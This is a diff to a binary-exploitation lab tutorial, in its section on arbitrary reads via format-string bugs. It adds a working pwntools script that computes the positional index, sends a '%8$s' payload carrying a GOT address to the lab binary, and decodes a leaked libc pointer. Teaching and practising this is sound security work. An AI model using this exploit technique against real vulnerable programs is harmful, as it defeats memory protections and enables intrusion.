@@ -139,16 +139,33 @@ For a remote forking service, the callback opens and closes one connection per p
 
 ## 3.5 Arbitrary reads
 
-An appended address plus `%s` reads memory at that address:
+An appended address plus `%s` reads memory at that address. If marker discovery shows that the buffer starts at positional argument `N`, and an appended address starts `A` bytes into that buffer, its argument index is:
 
-```python
-payload = b'%7$s.END'
-payload = payload.ljust(16, b'A') + p64(elf.got.puts)
-io.sendline(payload)
-data = io.recvuntil(b'.END', drop=True)
+```text
+index = N + A / word_size
 ```
 
-The exact `%7$s` index and 16-byte padding are illustrative. Calculate them from the buffer's discovered format offset and alignment. A robust pwntools pattern is `fmtstr_payload` for writes and `MemLeak`/`leak_remote` style callbacks for repeated reads where supported.
+`A` includes both the format directives and their padding, and must be aligned to the word size. On this 64-bit lab with the usual discovered offset `N=6`, placing the address 16 bytes into the buffer therefore selects `%8$s`:
+
+```python
+from pwn import *
+
+context.binary = elf = ELF('./labs/bin/format', checksec=False)
+io = process(elf.path)
+offset = int(args.OFFSET or 6)
+address_offset = 16
+index = offset + address_offset // context.bytes
+
+payload = f'%{index}$s.END'.encode()
+payload = payload.ljust(address_offset, b'A') + p64(elf.got.puts)
+io.sendlineafter(b'Enter a format string:\n', payload)
+leak = io.recvuntil(b'.END', drop=True)
+print(f'puts: {u64(leak[:8].ljust(8, bytes(1))):#x}')
+```
+
+Here the eight-byte format `%8$s.END` plus eight padding bytes puts the GOT address at byte offset 16. The lab's initial `puts` call has already resolved that GOT entry under lazy binding, so `%s` prints the resolved libc bytes up to the first NUL. `u64` restores a pointer value from those little-endian bytes; fewer than eight leaked bytes are zero-extended. Recheck `offset` if the compiled stack layout differs.
+
+For repeated reads, pass a callback implementing this send/receive transaction to pwntools' `MemLeak`; it must return bytes for the requested address while keeping the target alive. The direct example above does not need a separate leak helper.
 
 C-string semantics matter:
 
